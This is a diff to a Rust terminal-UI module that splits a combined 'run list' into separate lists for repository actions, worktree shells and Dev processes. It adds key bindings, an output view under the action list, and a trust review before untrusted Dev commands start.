@@ -1,12 +1,13 @@
-//! Run list (r, pick-action): the worktree's Dev command first (when the session has a workspace), then the
-//! repository's actions; untrusted repository ones are reviewed when chosen. ActionPickerPane renders it.
+//! Run lists. Not in the TS: one per thing that runs, each following one rule: Enter starts what is stopped and shows
+//! what runs, and x twice ([`crate::press_again`]) stops the selected row.
 //!
-//! Not in the TS: with named Dev processes (`devCommand` as a map), a row for each follows the Dev row, and the last
-//! rows, the worktree's shells and `+ New shell`, come with the Dev row (all belong to the session's worktree).
-//!
-//! Not in the TS: every row follows one rule. Enter starts what is stopped and opens what runs (on its tab); x twice
-//! ([`crate::press_again`]) stops the selected row, closes an extra shell or restarts the first one, killing whatever is
-//! stuck in it. Restarting anything else is x x, then Enter. `+ New shell` opens another (at most [`MAX_SHELLS`]).
+//! - `r`: the actions (named commands from the settings), one at a time per worktree. The last one's output shows
+//!   under the list, live while it runs (J/K scroll it), and `o` (or Enter on the running one) opens it full screen.
+//!   Untrusted repository actions are reviewed when chosen.
+//! - `T` on the Terminal tab: the worktree's shells, then `+ New shell` (at most [`MAX_SHELLS`]). x twice closes an
+//!   extra shell, or restarts the first one, killing whatever is stuck in it.
+//! - `T` on the Dev tab: Dev's named processes (`devCommand` as a map), to start or stop one alone. `D` starts and
+//!   stops them all.
 
 use std::rc::Rc;
 
@@ -16,18 +17,32 @@ use ratatui::layout::Rect;
 use deckhand_client::live::LiveClient;
 use deckhand_core::detail_texts::{ProjectAction, project_actions};
 use deckhand_core::display::{DetailLine, HintPart, MenuItem, MenuPaneLine, RowStatus, THEME, error_message};
-use deckhand_core::jsstr::js_trim;
 use deckhand_core::key::Input;
-use deckhand_protocol::data::{ActionRecord, ProjectInfo, RightPaneTab};
+use deckhand_protocol::data::{ActionRecord, AttachTarget, ProjectInfo, RightPaneTab};
 
-use crate::app::modes::browse::{dev_elsewhere, keep_newer_dev, run_dev, stopped_elsewhere, upsert_dev_running};
+use crate::app::modes::browse::{dev_elsewhere, keep_newer_dev, stopped_elsewhere, upsert_dev_running};
 use crate::app::state::{ActionProject, App, AppAction, AppCallback, Mode, ReviewLabels, ReviewSkip};
 use crate::app::{ProjectFn, ReviewOptions, hint_short, truthy};
 use crate::keymap::{Binding, HelpRef, KeySpec, Keymap, NamedKey};
 use crate::panes::dev::{dev_cell_size, dev_processes};
-use crate::panes::menu::{MenuPaneDetails, MenuPaneProps, menu_pane_height, render_menu_dialog};
+use crate::panes::menu::{
+    MenuDetailsProps, MenuPaneDetails, MenuPaneProps, menu_details_rows, menu_pane_budget, menu_pane_height,
+    render_menu_dialog,
+};
 use crate::panes::terminal::{MAX_SHELLS, TerminalView, shell_label, shells};
-use crate::primitives::{dialog_height, dialog_min_height, dialog_width};
+use crate::primitives::{dialog_height, dialog_max_height, dialog_min_height, dialog_width};
+
+/// Not in the TS: which run list is open.
+#[derive(Clone, Copy, Debug, Default, PartialEq, Eq)]
+pub enum RunListKind {
+    /// `r`: the actions.
+    #[default]
+    Actions,
+    /// `T` on the Terminal tab (or any tab but Dev): the worktree's shells.
+    Shells,
+    /// `T` on the Dev tab: Dev's named processes.
+    DevProcesses,
+}
 
 /// pick-action keys.
 pub static KEYMAP: Keymap = &[
@@ -52,7 +67,12 @@ pub static KEYMAP: Keymap = &[
     },
     Binding {
         keys: &[KeySpec::Named(NamedKey::Return)],
-        action: "start what is stopped, open what runs, or open another shell",
+        action: "start what is stopped, show what runs, or open another shell",
+        help: HelpRef::Topic("Dev & actions"),
+    },
+    Binding {
+        keys: &[KeySpec::Char("o")],
+        action: "open the running action full screen",
         help: HelpRef::Topic("Dev & actions"),
     },
     Binding {
@@ -67,10 +87,36 @@ pub static KEYMAP: Keymap = &[
     crate::keymap::SCROLL_DIALOG,
 ];
 
-/// TS: r in browse: the run list of the selected session's repository (the running action watched first).
+/// TS: r in browse: the actions of the selected session's repository (the last one watched first).
 pub fn open_run_list(app: &mut App) {
-    // The run list: the worktree's Dev command first, then every action of the session's repository (untrusted
-    // repository ones are reviewed when chosen).
+    open_list(app, RunListKind::Actions);
+}
+
+/// Not in the TS: T in browse: the shells of the selected session's worktree, or on the Dev tab its Dev processes.
+pub fn open_tab_list(app: &mut App) {
+    let Some(session) = app.selected_session() else {
+        return;
+    };
+    if crate::app::modes::browse::workspace_of(&session).is_none() {
+        app.set_error(Some(format!(
+            "No shells or Dev here: {}",
+            deckhand_core::workspace::no_workspace_reason(&session)
+        )));
+        return;
+    }
+    open_list(
+        app,
+        if app.browse.active_tab == RightPaneTab::Dev {
+            RunListKind::DevProcesses
+        } else {
+            RunListKind::Shells
+        },
+    );
+}
+
+/// Opens the `kind` run list for the selected session, once its repository config is read (and, for actions and
+/// Dev, the worktree's last action and Dev watched, so a row's state does not change under it just after it opens).
+fn open_list(app: &mut App, kind: RunListKind) {
     let session = app.selected_session();
     let session_id = session.as_ref().map(|session| session.id.clone());
     let action_cwd = session
@@ -82,12 +128,45 @@ pub fn open_run_list(app: &mut App) {
         let Some(project) = project else {
             return;
         };
+        if kind == RunListKind::DevProcesses
+            && dev_processes(&app.panes.dev).is_none()
+            && project.effective.dev_processes().is_none()
+        {
+            app.set_status(Some(
+                "Dev runs one command: D starts or stops it (a devCommand with several processes lists them here)"
+                    .to_owned(),
+            ));
+            return;
+        }
         app.action_picker.action_project = Some(ActionProject {
             project,
             cwd: cwd.clone(),
             session_id: session_id.clone(),
         });
-        app.action_picker.action_index = 0;
+        app.action_picker.kind = kind;
+        // Not in the TS: on the row that matters: the last action that ran here (its output shows), or the Dev process
+        // selected on the Dev tab.
+        app.action_picker.action_index = match kind {
+            RunListKind::Actions => {
+                let last = &app.panes.action;
+                let mine = last.session_id.is_some() && last.session_id == session_id;
+                let actions = project_actions(app.action_picker.action_project.as_ref().map(|p| &p.project));
+                actions
+                    .iter()
+                    .position(|action| mine && last.name.as_deref() == Some(action.name.as_str()))
+                    .unwrap_or(0)
+            }
+            RunListKind::DevProcesses => app
+                .selected_dev_process()
+                .and_then(|selected| {
+                    app.run_list_processes()
+                        .iter()
+                        .position(|process| process.name == selected.name)
+                })
+                .unwrap_or(0),
+            RunListKind::Shells => 0,
+        };
+        app.action_picker.output_scroll = 0;
         app.action_picker.press_again.clear();
         app.set_mode(Mode::PickAction);
     });
@@ -96,16 +175,13 @@ pub fn open_run_list(app: &mut App) {
         gate: Some(Rc::new(|_: &ProjectInfo| false)),
         ..ReviewOptions::default()
     };
-    // The picker says whether an action is still running in this worktree (x stops it) and which of Dev's named
-    // processes run (Dev's own tab may not be watched), whichever tab is shown. Not in the TS: it opens once both
-    // are in, so a row's state, its details and the hint do not change under it just after it opens.
     if let (Some(client), Some(id), true) = (
         app.client(),
         watched_id.as_ref().filter(|id| !id.is_empty()),
         truthy(app.selected_workspace().as_ref()),
     ) {
         let layout = app.layout();
-        let action = client.watch_action(Some(id), i64::from(layout.preview_cols), i64::from(layout.preview_rows));
+        let action = client.watch_action(Some(id), i64::from(output_cols(app)), i64::from(layout.preview_rows));
         let (cols, rows) = dev_size(app, dev_processes(&app.panes.dev).map_or(0, <[_]>::len));
         let dev = client.watch_dev(Some(id), i64::from(cols), i64::from(rows));
         // Busy (as reading the project is next): keys wait, the footer says it is working.
@@ -133,6 +209,14 @@ pub fn open_run_list(app: &mut App) {
     app.review_then(&action_cwd, Some(resume), options);
 }
 
+/// Not in the TS: the columns an action runs at: the width its output has under the run list (the dialog, less its
+/// border and padding and the output box's), so a line printed to the full width shows whole.
+pub fn output_cols(app: &App) -> u16 {
+    let layout = app.layout();
+    let bounds = Rect::new(0, 0, layout.preview_width, layout.content_height);
+    dialog_width(bounds).saturating_sub(8).max(20)
+}
+
 /// The size of each Dev PTY with `count` named processes (the preview's size for a single command).
 fn dev_size(app: &App, count: usize) -> (u16, u16) {
     let layout = app.layout();
@@ -142,7 +226,41 @@ fn dev_size(app: &App, count: usize) -> (u16, u16) {
     dev_cell_size(layout.pane_inner_width, layout.pane_inner_height, count)
 }
 
-/// Not in the TS: Enter on a Dev process row: starts it alone, or restarts it while it runs, then shows the Dev tab.
+/// Not in the TS: Enter on a stopped Dev process: starts it alone, after reviewing the repository's devCommand when it
+/// is not trusted yet (as `D` does), then shows it on the Dev tab.
+fn start_dev_process_reviewed(app: &mut App, name: &str, count: usize) {
+    let Some(cwd) = app.selected_session().map(|session| session.cwd) else {
+        return;
+    };
+    let name = name.to_owned();
+    let resume: AppAction<Option<ProjectInfo>> = Rc::new(move |app: &mut App, _: Option<ProjectInfo>| {
+        app.set_mode(Mode::PickAction);
+        start_dev_process(app, &name, false, count);
+    });
+    let options = ReviewOptions {
+        back: Some(Rc::new(|app: &mut App| app.set_mode(Mode::PickAction))),
+        gate: Some(Rc::new(|project: &ProjectInfo| {
+            project.needs_review
+                && project
+                    .project
+                    .config
+                    .dev_command
+                    .as_ref()
+                    .is_some_and(|dev| dev.text() != Some(""))
+        })),
+        labels: Some(Rc::new(|_: &ProjectInfo| ReviewLabels {
+            enter: Some(hint_short("enter trust & start", "enter trust")),
+            skip: None,
+        })),
+        purpose: Some(Rc::new(|_: &ProjectInfo| {
+            "About to start a Dev process from the repository devCommand".to_owned()
+        })),
+        ..ReviewOptions::default()
+    };
+    app.review_then(&cwd, Some(resume), options);
+}
+
+/// Not in the TS: starts Dev process `name` alone (or restarts it while it runs), then shows it on the Dev tab.
 fn start_dev_process(app: &mut App, name: &str, running: bool, count: usize) {
     let (Some(client), Some(session)) = (app.client(), app.selected_session()) else {
         return;
@@ -167,7 +285,7 @@ fn start_dev_process(app: &mut App, name: &str, running: bool, count: usize) {
                 }
                 let verb = if running { "Restarted" } else { "Started" };
                 app.set_status(Some(format!(
-                    "{verb} {name}{} · D stops Dev",
+                    "{verb} {name}{} · T lists the processes, D stops them all",
                     stopped_elsewhere(&elsewhere)
                 )));
             }
@@ -178,7 +296,7 @@ fn start_dev_process(app: &mut App, name: &str, running: bool, count: usize) {
     drop(task);
 }
 
-/// Not in the TS: x on a running Dev process row stops it (the other processes keep running).
+/// Not in the TS: x twice on a running Dev process: stops it (the other processes keep running).
 fn stop_dev_process(app: &mut App, name: &str) {
     let (Some(client), Some(session)) = (app.client(), app.selected_session()) else {
         return;
@@ -196,8 +314,8 @@ fn stop_dev_process(app: &mut App, name: &str) {
     drop(task);
 }
 
-/// Not in the TS: Enter on a shell's row: restarts that shell (stopping everything running in it), then shows it on
-/// the Terminal tab.
+/// Not in the TS: x twice on the first shell: restarts it (stopping everything running in it), then shows it on the
+/// Terminal tab.
 fn restart_shell(app: &mut App, shell: &ShellRow) {
     let (Some(client), Some(session)) = (app.client(), app.selected_session()) else {
         return;
@@ -250,7 +368,7 @@ fn open_shell(app: &mut App) {
     drop(task);
 }
 
-/// Not in the TS: x on an extra shell's row: closes it (stopping everything running in it).
+/// Not in the TS: x twice on an extra shell: closes it (stopping everything running in it).
 fn close_shell(app: &mut App, shell: &ShellRow) {
     let (Some(client), Some(session)) = (app.client(), app.selected_session()) else {
         return;
@@ -288,20 +406,16 @@ fn show_shell(app: &mut App, record: deckhand_protocol::data::TerminalRecord, id
     app.set_status(Some(status));
 }
 
-/// TS: the `run` closure of a picked action: starts it on the daemon and shows it on the Terminal tab.
+/// TS: the `run` closure of a picked action: starts it on the daemon. Not in the TS: its output shows under the run
+/// list, which stays open.
 fn run_picked(app: &mut App, client: &Rc<LiveClient>, session_id: &str, name: &str, cols: i64, rows: i64) {
     app.set_busy(true);
     let reply = client.run_action(session_id, name, cols, rows);
     let task = app.dispatch().spawn(reply, |app: &mut App, result| {
         match result {
             Ok(record) => {
-                // The action runs in its own process; the Terminal tab shows it until v switches back to the shell.
                 app.panes.action = record;
-                app.set_active_tab(RightPaneTab::Terminal);
-                app.panes.terminal_view = TerminalView::Action;
-                if app.mode == Mode::PickAction {
-                    app.set_mode(Mode::Browse);
-                }
+                app.action_picker.output_scroll = 0;
             }
             Err(error) => app.set_error(Some(error_message(&error))),
         }
@@ -319,11 +433,15 @@ fn run_action_row(app: &mut App, picked: &ProjectAction, action_project: &Action
         return;
     };
     let layout = app.layout();
-    let (cols, rows) = (i64::from(layout.preview_cols), i64::from(layout.preview_rows));
+    let (cols, rows) = (i64::from(output_cols(app)), i64::from(layout.preview_rows));
     let name = picked.name.clone();
     let run: AppCallback = {
         let name = name.clone();
-        Rc::new(move |app: &mut App| run_picked(app, &client, &session_id, &name, cols, rows))
+        // Back on the list (after a review too), where its output shows.
+        Rc::new(move |app: &mut App| {
+            app.set_mode(Mode::PickAction);
+            run_picked(app, &client, &session_id, &name, cols, rows);
+        })
     };
     if !picked.needs_trust {
         run(app);
@@ -361,105 +479,137 @@ fn run_action_row(app: &mut App, picked: &ProjectAction, action_project: &Action
     app.review_then(&action_project.cwd, Some(resume), options);
 }
 
+/// Not in the TS: `o` (or Enter on the running action): the running action full screen.
+fn attach_action(app: &mut App) {
+    let Some(session) = app.selected_session() else {
+        return;
+    };
+    if !app.panes.action.live {
+        app.set_status(Some("Nothing runs: Enter runs the selected action".to_owned()));
+        return;
+    }
+    app.attach_to(&session, AttachTarget::Action);
+}
+
 /// TS: the pick-action branch of the useTerminalInput handler.
 pub fn handle_pick_action(app: &mut App, input: &Input) {
     let key = &input.key;
     let text = input.input.as_str();
+    let kind = app.action_picker.kind;
     let action_project = app.action_picker.action_project.clone();
     let actions = project_actions(action_project.as_ref().map(|project| &project.project));
     let review_session_id = action_project.as_ref().and_then(|project| project.session_id.clone());
-    // Row 0 is the worktree's Dev command when the session has a workspace; its named processes and the actions
-    // follow, then the worktree's shell.
     let processes = app.run_list_processes();
-    let has_dev = app.run_list_has_dev();
     let shells = app.run_list_shells();
-    let dev_row = usize::from(has_dev) + processes.len();
-    let shell_rows = dev_row + actions.len();
-    let can_open = has_dev && shells.len() < MAX_SHELLS;
-    let rows = shell_rows + shells.len() + usize::from(can_open);
+    let can_open = shells.len() < MAX_SHELLS;
+    let rows = match kind {
+        RunListKind::Actions => actions.len(),
+        RunListKind::Shells => shells.len() + usize::from(can_open),
+        RunListKind::DevProcesses => processes.len(),
+    };
     let last = rows.saturating_sub(1);
-    // The handlers below read the index as it was when the key arrived (React state).
     let index = app.action_picker.action_index;
     // Not in the TS: h and ← close it too, as they go back from every pane.
     if key.escape || key.left_arrow || text == "h" {
         app.set_mode(Mode::Browse);
         return;
     }
+    // J/K (PgUp/PgDn) scroll the action's output, counted from its end.
+    if let Some(up) = crate::keymap::dialog_scroll(input) {
+        let page = app.action_picker.output_page.max(1);
+        let scroll = &mut app.action_picker.output_scroll;
+        *scroll = if up {
+            (*scroll + page).min(app.action_picker.output_max)
+        } else {
+            scroll.saturating_sub(page)
+        };
+        return;
+    }
+    let moved = |app: &mut App, to: usize| {
+        if app.action_picker.action_index != to {
+            app.action_picker.action_index = to;
+            app.action_picker.output_scroll = 0;
+        }
+    };
     if key.up_arrow || text == "k" {
-        app.action_picker.action_index = app.action_picker.action_index.saturating_sub(1);
+        moved(app, index.saturating_sub(1));
     }
     if key.down_arrow || text == "j" {
-        app.action_picker.action_index = last.min(app.action_picker.action_index + 1);
+        moved(app, last.min(index + 1));
     }
     if text == "g" || key.home {
-        app.action_picker.action_index = 0;
+        moved(app, 0);
     }
     if text == "G" || key.end {
-        app.action_picker.action_index = last;
+        moved(app, last);
     }
-    // Not in the TS: one rule for every row. Enter starts what is stopped and opens what runs; x twice stops or closes
-    // the selected row (on the first shell, restarts it); restarting is x x then Enter.
     let armed = app.action_picker.press_again.take();
+    if text == "o" && kind == RunListKind::Actions {
+        if running_action(app, review_session_id.as_deref()).is_some() {
+            attach_action(app);
+        } else {
+            app.set_status(Some("Nothing runs: Enter runs the selected action".to_owned()));
+        }
+        return;
+    }
     if text != "x" {
-        if let Some(shell) = index.checked_sub(shell_rows).and_then(|row| shells.get(row)) {
-            if key.return_ {
-                show_running_shell(app, shell.id);
+        if !key.return_ {
+            return;
+        }
+        match kind {
+            RunListKind::Actions => {
+                let Some(picked) = actions.get(index) else {
+                    return;
+                };
+                if running_action(app, review_session_id.as_deref()) == Some(picked.name.as_str()) {
+                    attach_action(app);
+                } else if let Some(action_project) = action_project.as_ref() {
+                    run_action_row(app, picked, action_project);
+                }
             }
-        } else if can_open && index == shell_rows + shells.len() {
-            if key.return_ {
-                open_shell(app);
+            RunListKind::Shells => {
+                if let Some(shell) = shells.get(index) {
+                    show_running_shell(app, shell.id);
+                } else if can_open && index == shells.len() {
+                    open_shell(app);
+                }
             }
-        } else if let Some(process) = index.checked_sub(1).and_then(|row| processes.get(row)) {
-            if key.return_ && process.running {
-                app.panes.dev_process = Some(process.name.clone());
-                show_tab_from_run_list(app, RightPaneTab::Dev);
-            } else if key.return_ {
-                start_dev_process(app, &process.name, false, processes.len());
-            }
-        } else if dev_row >= 1 && index == 0 {
-            if key.return_ && run_list_dev_runs(app) {
-                show_tab_from_run_list(app, RightPaneTab::Dev);
-            } else if key.return_ {
-                let back: AppCallback = Rc::new(|app: &mut App| app.set_mode(Mode::PickAction));
-                run_dev(app, Some(back), true);
-            }
-        } else if key.return_
-            && let Some(picked) = index.checked_sub(dev_row).and_then(|row| actions.get(row))
-        {
-            if running_action(app, review_session_id.as_deref()) == Some(picked.name.as_str()) {
-                app.panes.terminal_view = TerminalView::Action;
-                show_tab_from_run_list(app, RightPaneTab::Terminal);
-            } else if let Some(action_project) = action_project.as_ref() {
-                run_action_row(app, picked, action_project);
+            RunListKind::DevProcesses => {
+                let Some(process) = processes.get(index) else {
+                    return;
+                };
+                if process.running {
+                    app.panes.dev_process = Some(process.name.clone());
+                    app.set_active_tab(RightPaneTab::Dev);
+                    app.set_mode(Mode::Browse);
+                } else {
+                    start_dev_process_reviewed(app, &process.name, processes.len());
+                }
             }
         }
         return;
     }
-    // x: what the selected row would stop, and its menu key (what a second x must land on).
-    let target = if let Some(shell) = index.checked_sub(shell_rows).and_then(|row| shells.get(row)) {
-        let name = shell_noun(&shell.label);
-        Some((
-            format!("__shell:{}", shell.id),
-            if shell.id == 0 {
-                format!("restarts {name}")
-            } else {
-                format!("closes {name}")
-            },
-        ))
-    } else if can_open && index == shell_rows + shells.len() {
-        None
-    } else if let Some(process) = index.checked_sub(1).and_then(|row| processes.get(row)) {
-        process
-            .running
-            .then(|| (format!("__dev:{}", process.name), format!("stops {}", process.name)))
-    } else if dev_row >= 1 && index == 0 {
-        run_list_dev_runs(app).then(|| ("__dev".to_owned(), "stops Dev".to_owned()))
-    } else {
-        index
-            .checked_sub(dev_row)
-            .and_then(|row| actions.get(row))
+    // x: what the selected row would stop, and its key (what a second x must land on).
+    let target = match kind {
+        RunListKind::Actions => actions
+            .get(index)
             .filter(|picked| running_action(app, review_session_id.as_deref()) == Some(picked.name.as_str()))
-            .map(|picked| (picked.name.clone(), format!("stops {}", picked.name)))
+            .map(|picked| (picked.name.clone(), format!("stops {}", picked.name))),
+        RunListKind::Shells => shells.get(index).map(|shell| {
+            let name = shell_noun(&shell.label);
+            (
+                format!("__shell:{}", shell.id),
+                if shell.id == 0 {
+                    format!("restarts {name}")
+                } else {
+                    format!("closes {name}")
+                },
+            )
+        }),
+        RunListKind::DevProcesses => processes
+            .get(index)
+            .filter(|process| process.running)
+            .map(|process| (format!("__dev:{}", process.name), format!("stops {}", process.name))),
     };
     let Some((row_key, what)) = target else {
         app.set_status(Some("Nothing runs on this row".to_owned()));
@@ -470,19 +620,26 @@ pub fn handle_pick_action(app: &mut App, input: &Input) {
         app.set_status(Some(format!("x again {what}")));
         return;
     }
-    if let Some(shell) = index.checked_sub(shell_rows).and_then(|row| shells.get(row)) {
-        if shell.id == 0 {
-            restart_shell(app, shell);
-        } else {
-            close_shell(app, shell);
+    match kind {
+        RunListKind::Actions => {
+            if let Some(session_id) = review_session_id.filter(|id| !id.is_empty()) {
+                stop_running_action(app, &session_id);
+            }
         }
-    } else if let Some(process) = index.checked_sub(1).and_then(|row| processes.get(row)) {
-        stop_dev_process(app, &process.name);
-    } else if dev_row >= 1 && index == 0 {
-        let back: AppCallback = Rc::new(|app: &mut App| app.set_mode(Mode::PickAction));
-        run_dev(app, Some(back), true);
-    } else if let Some(session_id) = review_session_id.filter(|id| !id.is_empty()) {
-        stop_running_action(app, &session_id);
+        RunListKind::Shells => {
+            if let Some(shell) = shells.get(index) {
+                if shell.id == 0 {
+                    restart_shell(app, shell);
+                } else {
+                    close_shell(app, shell);
+                }
+            }
+        }
+        RunListKind::DevProcesses => {
+            if let Some(process) = processes.get(index) {
+                stop_dev_process(app, &process.name);
+            }
+        }
     }
 }
 
@@ -496,16 +653,6 @@ fn shell_noun(label: &str) -> String {
     }
 }
 
-/// Whether the selected session's worktree runs Dev (its record, or the Dev pane watching it live).
-fn run_list_dev_runs(app: &App) -> bool {
-    let selected = app.selected_session();
-    selected
-        .as_ref()
-        .is_some_and(|session| session.dev_running == Some(true))
-        || (app.panes.dev.session_id.as_deref() == selected.as_ref().map(|session| session.id.as_str())
-            && app.panes.dev.live)
-}
-
 /// The action running in the worktree of `session_id` (one at a time), by name.
 fn running_action<'a>(app: &'a App, session_id: Option<&str>) -> Option<&'a str> {
     let action = &app.panes.action;
@@ -513,16 +660,11 @@ fn running_action<'a>(app: &'a App, session_id: Option<&str>) -> Option<&'a str>
         .then(|| action.name.as_deref().unwrap_or("action"))
 }
 
-/// Enter on a running row: shows it on its tab, back on the session list.
-fn show_tab_from_run_list(app: &mut App, tab: RightPaneTab) {
-    app.set_active_tab(tab);
-    app.set_mode(Mode::Browse);
-}
-
 /// Enter on a shell's row: shows that shell on the Terminal tab.
 fn show_running_shell(app: &mut App, id: i64) {
     app.panes.terminal_view = TerminalView::Shell(id);
-    show_tab_from_run_list(app, RightPaneTab::Terminal);
+    app.set_active_tab(RightPaneTab::Terminal);
+    app.set_mode(Mode::Browse);
 }
 
 /// x twice on the running action's row: stops it.
@@ -541,12 +683,6 @@ fn stop_running_action(app: &mut App, session_id: &str) {
     drop(task);
 }
 
-/// TS: ActionPickerPane `dev`: the Dev row and whether it runs.
-#[derive(Clone, Copy, Debug, Default, PartialEq, Eq)]
-pub struct DevRow {
-    pub running: bool,
-}
-
 /// Not in the TS: the row of one of the worktree's shells (`Shell`, or `Shell 2` with several).
 #[derive(Clone, Debug, Default, PartialEq, Eq)]
 pub struct ShellRow {
@@ -562,18 +698,27 @@ pub struct DevProcessRow {
     pub running: bool,
 }
 
-/// TS: app.tsx ActionPickerPane props (width and height are the area's).
+/// TS: app.tsx ActionPickerPane props.
 #[derive(Clone, Copy, Debug)]
 pub struct ActionPickerPaneProps<'a> {
+    pub kind: RunListKind,
     pub project: Option<&'a ProjectInfo>,
     /// The worktree's last action, when it belongs to the picker's session.
-    pub running: Option<&'a ActionRecord>,
-    pub dev: Option<DevRow>,
-    /// Not in the TS: Dev's named processes, listed after the Dev row.
+    pub last: Option<&'a ActionRecord>,
+    /// Not in the TS: Dev's named processes.
     pub processes: &'a [DevProcessRow],
-    /// Not in the TS: the worktree's shells, listed after the actions (with the Dev row), then `+ New shell`.
+    /// Not in the TS: the worktree's shells.
     pub shells: &'a [ShellRow],
     pub selected_index: usize,
+    /// Not in the TS: how far the last action's output is scrolled up from its end.
+    pub output_scroll: usize,
+}
+
+/// How the last action's output was drawn: what J/K scroll by and how far.
+#[derive(Clone, Copy, Debug, Default, PartialEq, Eq)]
+pub struct OutputView {
+    pub page: usize,
+    pub max: usize,
 }
 
 /// A details line with a color.
@@ -586,204 +731,259 @@ fn colored(text: String, color: &'static str) -> DetailLine {
 }
 
 /// A details line cut instead of wrapped.
-fn command_line(text: String) -> DetailLine {
+fn cut(text: String, color: Option<&'static str>) -> DetailLine {
     DetailLine {
+        text,
+        color,
         nowrap: Some(true),
-        ..colored(text, THEME.active)
+        ..DetailLine::default()
     }
 }
 
-/// The run list's content for `props`' selection (a MenuPane's, owned).
+/// An action's state, as the run list says it (`● running`, `✓ exit 0`, `✗ exit 1`, ...).
+fn action_state(action: &ActionRecord) -> RowStatus {
+    let status = crate::panes::terminal::action_status(action);
+    let color = if action.live || status.text.starts_with('✓') {
+        THEME.success
+    } else if status.text.starts_with('✗') {
+        THEME.error
+    } else {
+        THEME.muted
+    };
+    RowStatus {
+        text: status.text,
+        color: Some(color),
+    }
+}
+
+/// The run list's content for `props`' selection (a MenuPane's, owned), with `output_rows` rows for the selected
+/// action's output (none when measuring).
 struct RunList {
-    subtitle: [MenuPaneLine; 1],
+    title: &'static str,
+    subtitle: Vec<MenuPaneLine>,
     items: Vec<MenuItem>,
     details: Option<MenuPaneDetails>,
     hint: Vec<HintPart>,
+    empty: &'static str,
+    output: OutputView,
 }
 
 impl RunList {
     fn pane(&self, selected: usize) -> MenuPaneProps<'_> {
         MenuPaneProps {
-            title: "Run",
+            title: self.title,
             subtitle: &self.subtitle,
             items: &self.items,
             selected,
             details: self.details.as_ref(),
-            empty: Some("No actions configured (C → Settings › Actions adds one)"),
+            empty: Some(self.empty),
             hint: &self.hint,
             label_width: None,
         }
     }
 }
 
-/// TS: app.tsx ActionPickerPane (a MenuPane), as a dialog as tall as its tallest row's details need, so it keeps
-/// its size as the selection moves.
-pub fn render_action_picker_pane(props: &ActionPickerPaneProps<'_>, buf: &mut Buffer, area: Rect) {
+/// TS: app.tsx ActionPickerPane (a MenuPane), as a dialog. With an action's output to show it is as tall as it gets,
+/// the output under the list; otherwise as tall as its tallest row's details need, so it keeps its size as the
+/// selection moves. Returns how the output was drawn.
+pub fn render_action_picker_pane(props: &ActionPickerPaneProps<'_>, buf: &mut Buffer, area: Rect) -> OutputView {
     let width = usize::from(dialog_width(area));
-    let count = run_list(props).items.len().max(1);
-    let height = (0..count)
-        .map(|index| {
-            let other = ActionPickerPaneProps {
-                selected_index: index,
-                ..*props
-            };
-            let list = run_list(&other);
-            // The pane's height counts its border; the dialog's rows do not.
-            dialog_height(area, menu_pane_height(&list.pane(index), width).saturating_sub(2), 0)
-        })
-        .max()
-        .unwrap_or_else(|| dialog_min_height(area));
-    let list = run_list(props);
+    let with_output = props.kind == RunListKind::Actions && props.last.is_some();
+    let height = if with_output {
+        dialog_max_height(area)
+    } else {
+        let count = run_list(props, None).items.len().max(1);
+        (0..count)
+            .map(|index| {
+                let other = ActionPickerPaneProps {
+                    selected_index: index,
+                    ..*props
+                };
+                let list = run_list(&other, None);
+                // The pane's height counts its border; the dialog's rows do not.
+                dialog_height(area, menu_pane_height(&list.pane(index), width).saturating_sub(2), 0)
+            })
+            .max()
+            .unwrap_or_else(|| dialog_min_height(area))
+    };
+    // The rows the details box gets in a pane this tall, less its border, its title and the lines above the output.
+    let measured = run_list(props, Some(0));
+    let budget = menu_pane_budget(
+        measured.subtitle.len(),
+        measured.items.len(),
+        true,
+        usize::from(height.saturating_sub(2)),
+    );
+    // The rows above the output as drawn: a long line (an untrusted action's warning) wraps.
+    let above = measured.details.as_ref().map_or(0, |details| {
+        menu_details_rows(
+            &MenuDetailsProps {
+                title: &details.title,
+                lines: &details.lines,
+                rows: None,
+            },
+            width.saturating_sub(4),
+        )
+        .len()
+        .saturating_sub(1)
+    });
+    let output_rows = budget.details_rows.saturating_sub(3 + above);
+    let list = run_list(props, Some(output_rows));
     render_menu_dialog(&list.pane(props.selected_index), buf, area, height);
+    list.output
 }
 
 /// The run list's content (TS: ActionPickerPane's body).
-fn run_list(props: &ActionPickerPaneProps<'_>) -> RunList {
-    let project = props.project;
-    let actions = project_actions(project);
-    let processes = if props.dev.is_some() { props.processes } else { &[] };
-    let dev_command = if processes.is_empty() {
-        project
-            .and_then(|project| project.effective.dev_command_text())
-            .map(js_trim)
-            .filter(|command| !command.is_empty())
-            .unwrap_or("dev")
-            .to_owned()
-    } else {
-        processes
-            .iter()
-            .map(|process| process.name.as_str())
-            .collect::<Vec<_>>()
-            .join(" + ")
-    };
-    let dev_offset = usize::from(props.dev.is_some()) + processes.len();
-    let on_dev = props.dev.is_some() && props.selected_index == 0;
-    let on_process = props
-        .selected_index
-        .checked_sub(1)
-        .and_then(|row| processes.get(row))
-        .filter(|_| props.dev.is_some());
-    let selected = props
-        .selected_index
-        .checked_sub(dev_offset)
-        .and_then(|row| actions.get(row));
-    // With the Dev row the worktree has at least its first shell.
-    let first = [ShellRow {
-        id: 0,
-        label: "Shell".to_owned(),
-    }];
-    let shells = match props.dev {
-        Some(_) if props.shells.is_empty() => &first[..],
-        Some(_) => props.shells,
-        None => &[],
-    };
-    let shell_offset = dev_offset + actions.len();
-    let on_shell = props
-        .selected_index
-        .checked_sub(shell_offset)
-        .and_then(|row| shells.get(row));
-    let can_open = props.dev.is_some() && shells.len() < MAX_SHELLS;
-    let on_new_shell = can_open && props.selected_index == shell_offset + shells.len();
-    let untrusted_dev = props.dev.is_some()
-        && project.is_some_and(|project| {
-            project.needs_review
-                && project
-                    .project
-                    .config
-                    .dev_command
-                    .as_ref()
-                    .is_some_and(|dev| dev.text() != Some(""))
-        });
-    let untrusted = actions.iter().any(|action| action.needs_trust) || untrusted_dev;
-    // TS `running?.live ? running.name ?? 'action' : undefined`, used for its truthiness and text.
-    let running_name = props
-        .running
-        .filter(|running| running.live)
-        .map(|running| running.name.clone().unwrap_or_else(|| "action".to_owned()))
-        .filter(|name| !name.is_empty());
+fn run_list(props: &ActionPickerPaneProps<'_>, output_rows: Option<usize>) -> RunList {
+    match props.kind {
+        RunListKind::Actions => actions_list(props, output_rows),
+        RunListKind::Shells => shells_list(props),
+        RunListKind::DevProcesses => processes_list(props),
+    }
+}
 
-    let subtitle = [if untrusted {
+fn actions_list(props: &ActionPickerPaneProps<'_>, output_rows: Option<usize>) -> RunList {
+    let actions = project_actions(props.project);
+    let selected = actions.get(props.selected_index);
+    let last = props.last;
+    let last_name = last.map(|last| last.name.clone().unwrap_or_else(|| "action".to_owned()));
